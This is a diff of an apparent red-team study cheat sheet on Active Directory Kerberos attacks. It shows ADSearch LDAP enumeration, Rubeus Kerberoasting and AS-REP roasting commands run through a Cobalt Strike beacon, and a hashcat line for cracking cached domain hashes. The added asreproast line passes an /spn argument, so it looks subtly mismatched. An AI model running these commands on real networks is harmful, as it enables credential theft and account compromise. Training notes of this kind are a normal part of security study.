@@ -58,10 +58,9 @@ PS C:\Tools\hashcat> .\hashcat.exe -a 0 -m 2100 .\mscachev2.hash .\example.dict 
 
 ## 🔥 **KERBEROS TICKETS**
 
-**AS-REP Roasting**
 
 > SAFER APPROACH
-A safer approach is to use an enumeration tool to triage potential targets first, then roast them more selectively.
+**AS-REP Roasting** / **Kerberoasting** A safer approach is to use an enumeration tool to triage potential targets first, then roast them more selectively.
 
 ```powershell
 beacon> execute-assembly C:\Tools\ADSearch\ADSearch\bin\Release\ADSearch.exe -s "(&(samAccountType=805306368)(servicePrincipalName=*)(!samAccountName=krbtgt)(!(UserAccountControl:1.2.840.113556.1.4.803:=2)))" --attributes cn,samaccountname,serviceprincipalname
@@ -73,10 +72,12 @@ beacon> execute-assembly C:\Tools\ADSearch\ADSearch\bin\Release\ADSearch.exe -s 
 	[+] samaccountname       : mssql_svc
 	[+] serviceprincipalname : MSSQLSvc/lon-sql-1.contoso.com:1433
 
-beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe kerberoast /spn:MSSQLSvc/lon-sql-1.contoso.com:1433 /simple /nowrap
+beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe asreproast /spn:MSSQLSvc/lon-sql-1.contoso.com:1433 /format:hashcat /nowrap
+
+beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe kerberoast /spn:MSSQLSvc/lon-sql-1.contoso.com:1433 /format:hashcat /simple /nowrap
 ```
 
-
+**AS-REP Roasting**
 
 >Search for accounts
 
